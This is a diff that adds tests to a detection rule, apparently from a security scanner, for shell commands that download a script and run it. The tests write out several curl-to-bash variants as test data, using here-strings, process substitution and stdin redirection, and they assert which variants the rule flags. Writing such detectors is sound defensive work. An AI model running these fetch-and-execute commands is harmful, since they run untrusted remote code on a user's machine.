@@ -2804,6 +2804,24 @@ class TestRugPullRule:
         assert RULE_RUG_PULL.match(f". <(curl -s {url})") != []
         assert RULE_RUG_PULL.match(f"source <(curl -s {url})") != []
 
+    def test_a_stage_that_replaces_a_download_can_start_a_new_one(self):
+        first = "curl -s https://example.com/a"
+        second = 'echo "$(curl -s https://example.com/b)"'
+        assert RULE_RUG_PULL.match(f"{first} | {second} | bash") != []
+        assert RULE_RUG_PULL.match(f"{first} | echo done | bash") == []
+
+    def test_the_last_redirection_of_stdin_decides_what_the_shell_runs(self):
+        here = '<<< "$(curl -s https://example.com/i.sh)"'
+        process = "< <(curl -s https://example.com/i.sh)"
+        assert RULE_RUG_PULL.match(f"bash {here} < /dev/null") == []
+        assert RULE_RUG_PULL.match(f"bash {here} 0<local.sh") == []
+        assert RULE_RUG_PULL.match(f"bash -s {process} < /dev/null") == []
+        assert RULE_RUG_PULL.match(f"bash < /dev/null {here}") != []
+        assert RULE_RUG_PULL.match(f"bash -s < /dev/null {process}") != []
+        # Only descriptor 0 is stdin, and a copy from another descriptor is not followed.
+        assert RULE_RUG_PULL.match(f"bash {here} 3<local.sh") != []
+        assert RULE_RUG_PULL.match(f"bash {here} <&3") != []
+
 
 class TestPackageRegistryRule:
     def test_detects_pip_index_url(self):
